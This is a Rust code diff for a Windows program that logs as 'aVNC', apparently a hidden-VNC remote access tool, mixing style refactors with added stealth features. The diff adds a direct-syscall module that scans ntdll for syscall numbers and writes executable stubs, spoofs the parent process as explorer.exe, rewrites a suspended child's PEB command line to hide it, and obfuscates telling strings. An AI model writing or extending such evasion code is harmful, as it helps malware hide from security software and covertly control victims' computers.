@@ -123,10 +123,9 @@ pub fn find_latest_discord_exe() -> Option<String> {
     if let Ok(entries) = std::fs::read_dir(discord_dir) {
         for entry in entries.flatten() {
             let path = entry.path();
-            if path.is_dir() {
-                if let Some(name) = path.file_name().and_then(|n| n.to_str()) {
-                    if name.starts_with("app-") {
-                        let ver_str = &name[4..];
+            if path.is_dir()
+                && let Some(name) = path.file_name().and_then(|n| n.to_str())
+                    && let Some(ver_str) = name.strip_prefix("app-") {
                         let ver_parts: Vec<u32> = ver_str
                             .split('.')
                             .map(|s| s.parse::<u32>().unwrap_or(0))
@@ -139,8 +138,6 @@ pub fn find_latest_discord_exe() -> Option<String> {
                             }
                         }
                     }
-                }
-            }
         }
     }
     latest_path
@@ -153,24 +150,22 @@ pub fn find_browser_in_registry(exe_name: &str) -> Option<String> {
     let path = format!(r"SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\{}", exe_name);
     
     // 1. Try HKEY_CURRENT_USER first (user-local installation)
-    if let Ok(hkcu) = RegKey::predef(HKEY_CURRENT_USER).open_subkey_with_flags(&path, KEY_READ) {
-        if let Ok(val) = hkcu.get_value::<String, _>("") {
+    if let Ok(hkcu) = RegKey::predef(HKEY_CURRENT_USER).open_subkey_with_flags(&path, KEY_READ)
+        && let Ok(val) = hkcu.get_value::<String, _>("") {
             let cleaned = val.trim_matches('"').to_string();
             if std::path::Path::new(&cleaned).exists() {
                 return Some(cleaned);
             }
         }
-    }
     
     // 2. Try HKEY_LOCAL_MACHINE next (system-wide installation)
-    if let Ok(hklm) = RegKey::predef(HKEY_LOCAL_MACHINE).open_subkey_with_flags(&path, KEY_READ) {
-        if let Ok(val) = hklm.get_value::<String, _>("") {
+    if let Ok(hklm) = RegKey::predef(HKEY_LOCAL_MACHINE).open_subkey_with_flags(&path, KEY_READ)
+        && let Ok(val) = hklm.get_value::<String, _>("") {
             let cleaned = val.trim_matches('"').to_string();
             if std::path::Path::new(&cleaned).exists() {
                 return Some(cleaned);
             }
         }
-    }
     
     None
 }
@@ -258,13 +253,11 @@ pub fn cleanup_old_profiles() {
         if let Ok(entries) = std::fs::read_dir(temp_path) {
             for entry in entries.flatten() {
                 let p = entry.path();
-                if p.is_dir() {
-                    if let Some(name) = p.file_name().and_then(|n| n.to_str()) {
-                        if name.starts_with("~DF") && name.ends_with(".tmp") {
+                if p.is_dir()
+                    && let Some(name) = p.file_name().and_then(|n| n.to_str())
+                        && name.starts_with("~DF") && name.ends_with(".tmp") {
                             let _ = std::fs::remove_dir_all(&p);
                         }
-                    }
-                }
             }
         }
     }
@@ -345,7 +338,58 @@ fn create_env_block(appdata: &str, local_appdata: &str) -> Vec<u16> {
     block
 }
 
-#[cfg(windows)]
+#[cfg(all(windows, target_arch = "x86_64"))]
+pub mod syscalls {
+    use std::ffi::c_void;
+
+    pub unsafe fn get_ssn_by_name(name: &str) -> u32 { unsafe {
+        use windows::Win32::System::LibraryLoader::{GetModuleHandleW, GetProcAddress};
+        use windows::core::{PCWSTR, PCSTR};
+        let ntdll_name: Vec<u16> = obf_macro::obf!("ntdll.dll").as_str().encode_utf16().chain(std::iter::once(0)).collect();
+        let h_ntdll = GetModuleHandleW(PCWSTR(ntdll_name.as_ptr())).unwrap_or_default();
+        if h_ntdll.is_invalid() { return 0; }
+        let c_name = std::ffi::CString::new(name).unwrap();
+        let addr = GetProcAddress(h_ntdll, PCSTR(c_name.as_ptr() as *const u8));
+        if let Some(func) = addr {
+            let ptr = func as *const u8;
+            if *ptr == 0x4C && *ptr.add(1) == 0x8B && *ptr.add(2) == 0xD1 && *ptr.add(3) == 0xB8 {
+                return *(ptr.add(4) as *const u32);
+            }
+            for i in 1..=500 {
+                let down = ptr.add(i * 32);
+                if *down == 0x4C && *down.add(1) == 0x8B && *down.add(2) == 0xD1 && *down.add(3) == 0xB8 {
+                    return (*(down.add(4) as *const u32)) - i as u32;
+                }
+                let up = ptr.sub(i * 32);
+                if *up == 0x4C && *up.add(1) == 0x8B && *up.add(2) == 0xD1 && *up.add(3) == 0xB8 {
+                    return (*(up.add(4) as *const u32)) + i as u32;
+                }
+            }
+        }
+        0
+    }}
+
+    pub unsafe fn create_syscall_stub(ssn: u32) -> *mut c_void { unsafe {
+        use windows::Win32::System::Memory::{VirtualAlloc, VirtualProtect, MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE, PAGE_EXECUTE_READ};
+        let stub_len = 11;
+        let mem = VirtualAlloc(None, stub_len, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        if mem.is_null() { return std::ptr::null_mut(); }
+        
+        let mem_slice = std::slice::from_raw_parts_mut(mem as *mut u8, stub_len);
+        mem_slice[0] = 0x4C; mem_slice[1] = 0x8B; mem_slice[2] = 0xD1;
+        mem_slice[3] = 0xB8;
+        let ssn_bytes = ssn.to_le_bytes();
+        mem_slice[4..8].copy_from_slice(&ssn_bytes);
+        mem_slice[8] = 0x0F; mem_slice[9] = 0x05;
+        mem_slice[10] = 0xC3;
+        
+        let mut old_protect = windows::Win32::System::Memory::PAGE_PROTECTION_FLAGS(0);
+        let _ = VirtualProtect(mem, stub_len, PAGE_EXECUTE_READ, &mut old_protect);
+        mem
+    }}
+}
+
+#[cfg(all(windows, target_arch = "x86_64"))]
 #[repr(C)]
 pub struct UNICODE_STRING {
     pub length: u16,
@@ -354,7 +398,7 @@ pub struct UNICODE_STRING {
     pub buffer: *mut u16,
 }
 
-#[cfg(windows)]
+#[cfg(all(windows, target_arch = "x86_64"))]
 #[repr(C)]
 pub struct RTL_USER_PROCESS_PARAMETERS {
     pub maximum_length: u32,
@@ -373,7 +417,7 @@ pub struct RTL_USER_PROCESS_PARAMETERS {
     pub command_line: UNICODE_STRING,
 }
 
-#[cfg(windows)]
+#[cfg(all(windows, target_arch = "x86_64"))]
 #[repr(C)]
 pub struct PEB {
     pub inherited_address_space: u8,
@@ -387,7 +431,7 @@ pub struct PEB {
     pub process_parameters: *mut RTL_USER_PROCESS_PARAMETERS,
 }
 
-#[cfg(windows)]
+#[cfg(all(windows, target_arch = "x86_64"))]
 #[repr(C)]
 pub struct PROCESS_BASIC_INFORMATION {
     pub exit_status: i32,
@@ -411,13 +455,12 @@ pub fn spawn_isolated_app(
     let expanded_cmdline = expand_env_vars(raw_path);
     let (mut program, mut args) = parse_command_line(&expanded_cmdline);
 
-    if program.to_lowercase().contains("discord\\update.exe") {
-        if let Some(real_discord) = find_latest_discord_exe() {
+    if program.to_lowercase().contains("discord\\update.exe")
+        && let Some(real_discord) = find_latest_discord_exe() {
             tracing::info!("aVNC: Intercepted Discord launcher, resolved to direct exe: '{}'", real_discord);
             program = real_discord;
             args = Vec::new();
         }
-    }
 
     let resolved_program = resolve_browser_path(&program);
     tracing::info!("aVNC: Spawning isolated program: '{}' (resolved from '{}') with args {:?}", resolved_program, program, args);
@@ -497,12 +540,7 @@ pub fn spawn_isolated_app(
     let mut resolved_program_utf16: Vec<u16> = resolved_program.encode_utf16().collect();
     resolved_program_utf16.push(0);
     
-    let real_len = cmdline_utf16.len() - 1;
-    let mut dummy_cmdline = String::from(obf_macro::obf!("\"C:\\Windows\\System32\\explorer.exe\"").as_str());
-    if real_len > dummy_cmdline.encode_utf16().count() {
-        let pad_len = real_len - dummy_cmdline.encode_utf16().count();
-        dummy_cmdline.push_str(&" ".repeat(pad_len));
-    }
+    let dummy_cmdline = String::from(obf_macro::obf!("\"C:\\Windows\\System32\\explorer.exe\"").as_str());
     let mut dummy_cmdline_utf16: Vec<u16> = dummy_cmdline.encode_utf16().collect();
     dummy_cmdline_utf16.push(0);
     
@@ -517,19 +555,18 @@ pub fn spawn_isolated_app(
         use windows::Win32::System::Diagnostics::ToolHelp::{CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS};
         use windows::Win32::System::Threading::{OpenProcess, PROCESS_CREATE_PROCESS};
         let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-        if let Ok(snapshot) = snapshot {
-            if !snapshot.is_invalid() {
+        if let Ok(snapshot) = snapshot
+            && !snapshot.is_invalid() {
                 let mut pe32 = PROCESSENTRY32W::default();
                 pe32.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
                 if Process32FirstW(snapshot, &mut pe32).is_ok() {
                     loop {
                         let name = String::from_utf16_lossy(&pe32.szExeFile);
-                        if name.starts_with(obf_macro::obf!("explorer.exe").as_str()) {
-                            if let Ok(h) = OpenProcess(PROCESS_CREATE_PROCESS, BOOL(0), pe32.th32ProcessID) {
+                        if name.starts_with(obf_macro::obf!("explorer.exe").as_str())
+                            && let Ok(h) = OpenProcess(PROCESS_CREATE_PROCESS, BOOL(0), pe32.th32ProcessID) {
                                 parent_handle = Some(h);
                                 break;
                             }
-                        }
                         if Process32NextW(snapshot, &mut pe32).is_err() {
                             break;
                         }
@@ -537,7 +574,6 @@ pub fn spawn_isolated_app(
                 }
                 let _ = CloseHandle(snapshot);
             }
-        }
     }
 
     let mut siex = STARTUPINFOEXW::default();
@@ -562,14 +598,13 @@ pub fn spawn_isolated_app(
     let mut process_flags = NORMAL_PRIORITY_CLASS | CREATE_UNICODE_ENVIRONMENT | CREATE_SUSPENDED;
     
     unsafe {
-        if InitializeProcThreadAttributeList(lp_attr_list, 1, 0, &mut attr_size).is_ok() {
-            if let Some(h) = parent_handle {
-                let h_ptr = h.0 as *mut std::ffi::c_void;
-                if UpdateProcThreadAttribute(
+        if InitializeProcThreadAttributeList(lp_attr_list, 1, 0, &mut attr_size).is_ok()
+            && let Some(_h) = parent_handle
+                && UpdateProcThreadAttribute(
                     lp_attr_list,
                     0,
                     PROC_THREAD_ATTRIBUTE_PARENT_PROCESS as usize,
-                    Some(&h_ptr as *const _ as *const std::ffi::c_void),
+                    Some(parent_handle.as_ref().unwrap() as *const _ as *const std::ffi::c_void),
                     std::mem::size_of::<HANDLE>(),
                     None,
                     None,
@@ -578,13 +613,11 @@ pub fn spawn_isolated_app(
                     process_flags |= windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT;
                     tracing::info!("{}", obf_macro::obf!("aVNC: PPID Spoofing enabled (parent: explorer.exe)").as_str());
                 }
-            }
-        }
     }
 
     let mut pi = PROCESS_INFORMATION::default();
 
-    unsafe {
+    let create_res = unsafe {
         CreateProcessW(
             PCWSTR(resolved_program_utf16.as_ptr()),
             PWSTR(dummy_cmdline_utf16.as_mut_ptr()),
@@ -594,34 +627,34 @@ pub fn spawn_isolated_app(
             process_flags,
             Some(env_block.as_mut_ptr() as *const _),
             PCWSTR::null(),
-            &mut siex.StartupInfo,
+            &siex.StartupInfo,
             &mut pi,
-        ).map_err(|e| anyhow::anyhow!("CreateProcessW failed: {}", e))?;
-        
-        let _ = CloseHandle(pi.hThread);
-        
-        if let Some(h) = parent_handle {
-            let _ = CloseHandle(h);
-        }
-        
-        if process_flags & windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT != windows::Win32::System::Threading::PROCESS_CREATION_FLAGS(0) {
-            DeleteProcThreadAttributeList(lp_attr_list);
-        }
+        )
+    };
+    
+    if let Some(h) = parent_handle {
+        unsafe { let _ = CloseHandle(h); }
+    }
+    
+    if process_flags & windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT != windows::Win32::System::Threading::PROCESS_CREATION_FLAGS(0) {
+        unsafe { DeleteProcThreadAttributeList(lp_attr_list); }
+    }
+    
+    create_res.map_err(|e| anyhow::anyhow!("CreateProcessW failed: {}", e))?;
+    
+    unsafe {
 
         // PEB Spoofing for Command Line
         use windows::Win32::System::Diagnostics::Debug::{ReadProcessMemory, WriteProcessMemory};
-        let ntdll_name: Vec<u16> = obf_macro::obf!("ntdll.dll").as_str().encode_utf16().chain(std::iter::once(0)).collect();
-        let ntdll = windows::Win32::System::LibraryLoader::GetModuleHandleW(PCWSTR(ntdll_name.as_ptr())).unwrap_or_default();
-        if !ntdll.is_invalid() {
-            let func_name = std::ffi::CString::new(obf_macro::obf!("NtQueryInformationProcess").as_str()).unwrap();
-            if let Some(ptr) = windows::Win32::System::LibraryLoader::GetProcAddress(ntdll, windows::core::PCSTR(func_name.as_ptr() as *const u8)) {
-                let nt_query_information_process: extern "system" fn(
-                    HANDLE,
-                    u32,
-                    *mut std::ffi::c_void,
-                    u32,
-                    *mut u32,
-                ) -> i32 = std::mem::transmute(ptr);
+        use windows::Win32::System::Memory::{VirtualAllocEx, MEM_COMMIT, MEM_RESERVE, PAGE_READWRITE};
+        
+        let ssn = syscalls::get_ssn_by_name(obf_macro::obf!("NtQueryInformationProcess").as_str());
+        if ssn != 0 {
+            let stub = syscalls::create_syscall_stub(ssn);
+            if !stub.is_null() {
+                let nt_query_information_process: unsafe extern "system" fn(
+                    HANDLE, u32, *mut std::ffi::c_void, u32, *mut u32
+                ) -> i32 = std::mem::transmute(stub);
 
                 let mut pbi = PROCESS_BASIC_INFORMATION {
                     exit_status: 0,
@@ -655,36 +688,48 @@ pub fn spawn_isolated_app(
                                 
                                 let real_byte_len = ((cmdline_utf16.len() - 1) * 2) as u16;
                                 let mut bytes_written = 0;
-                                let _ = WriteProcessMemory(
-                                    pi.hProcess,
-                                    params.command_line.buffer as *mut _,
-                                    cmdline_utf16.as_ptr() as *const _,
-                                    real_byte_len as usize + 2, // Include null
-                                    Some(&mut bytes_written)
-                                );
                                 
-                                params.command_line.length = real_byte_len;
-                                let p_cmdline_length = peb.process_parameters as usize + 0x70; // Offset of CommandLine
-                                let _ = WriteProcessMemory(
-                                    pi.hProcess,
-                                    p_cmdline_length as *mut _,
-                                    &params.command_line.length as *const _ as *const _,
-                                    2,
-                                    Some(&mut bytes_written)
-                                );
-                                tracing::info!("aVNC: PEB spoofed command line successfully");
+                                // SOTA Memory Allocation for real command line
+                                let alloc_size = real_byte_len as usize + 2;
+                                let new_cmdline_mem = VirtualAllocEx(pi.hProcess, None, alloc_size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+                                
+                                if !new_cmdline_mem.is_null() {
+                                    let _ = WriteProcessMemory(
+                                        pi.hProcess,
+                                        new_cmdline_mem,
+                                        cmdline_utf16.as_ptr() as *const _,
+                                        alloc_size,
+                                        Some(&mut bytes_written)
+                                    );
+                                    
+                                    params.command_line.buffer = new_cmdline_mem as *mut u16;
+                                    params.command_line.length = real_byte_len;
+                                    params.command_line.maximum_length = real_byte_len + 2;
+                                    
+                                    // Overwrite the UNICODE_STRING inside RTL_USER_PROCESS_PARAMETERS
+                                    let p_cmdline = peb.process_parameters as usize + 0x70; // Offset of CommandLine in x64
+                                    let _ = WriteProcessMemory(
+                                        pi.hProcess,
+                                        p_cmdline as *mut _,
+                                        &params.command_line as *const _ as *const _,
+                                        std::mem::size_of::<UNICODE_STRING>(),
+                                        Some(&mut bytes_written)
+                                    );
+                                    tracing::info!("aVNC: PEB spoofed command line successfully with SOTA memory allocation (Direct Syscall)");
+                                }
                             }
                         }
                     }
                 }
+                let _ = windows::Win32::System::Memory::VirtualFree(stub, 0, windows::Win32::System::Memory::MEM_RELEASE);
             }
         }
-        
-        let _ = windows::Win32::System::Threading::ResumeThread(pi.hThread);
         
         if let Some(job) = job_guard.handle {
             let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
         }
+        let _ = windows::Win32::System::Threading::ResumeThread(pi.hThread);
+        let _ = CloseHandle(pi.hThread);
         let _ = CloseHandle(pi.hProcess);
     }
 
@@ -731,22 +776,16 @@ pub fn build_descendant_set(target_pid: u32) -> std::collections::HashSet<u32> {
     }
 
     unsafe {
-        let ntdll_name: Vec<u16> = obf_macro::obf!("ntdll.dll").as_str().encode_utf16().chain(std::iter::once(0)).collect();
-        let ntdll = windows::Win32::System::LibraryLoader::GetModuleHandleW(windows::core::PCWSTR(ntdll_name.as_ptr())).unwrap_or_default();
-        if ntdll.is_invalid() {
-            return valid_pids;
-        }
-
-        let func_name = std::ffi::CString::new(obf_macro::obf!("NtQuerySystemInformation").as_str()).unwrap();
-        let nt_query_system_information_ptr = windows::Win32::System::LibraryLoader::GetProcAddress(ntdll, windows::core::PCSTR(func_name.as_ptr() as *const u8));
-        
-        if let Some(ptr) = nt_query_system_information_ptr {
-            let nt_query_system_information: extern "system" fn(
-                SYSTEM_INFORMATION_CLASS,
-                *mut c_void,
-                u32,
-                *mut u32,
-            ) -> NTSTATUS = std::mem::transmute(ptr);
+        let ssn = syscalls::get_ssn_by_name(obf_macro::obf!("NtQuerySystemInformation").as_str());
+        if ssn != 0 {
+            let stub = syscalls::create_syscall_stub(ssn);
+            if !stub.is_null() {
+                let nt_query_system_information: extern "system" fn(
+                    SYSTEM_INFORMATION_CLASS,
+                    *mut c_void,
+                    u32,
+                    *mut u32,
+                ) -> NTSTATUS = std::mem::transmute(stub);
 
             let mut buffer_size: u32 = 0;
             let mut status = nt_query_system_information(SYSTEM_PROCESS_INFORMATION, std::ptr::null_mut(), 0, &mut buffer_size);
@@ -786,6 +825,8 @@ pub fn build_descendant_set(target_pid: u32) -> std::collections::HashSet<u32> {
                         }
                     }
                 }
+            }
+                let _ = windows::Win32::System::Memory::VirtualFree(stub, 0, windows::Win32::System::Memory::MEM_RELEASE);
             }
         }
     }
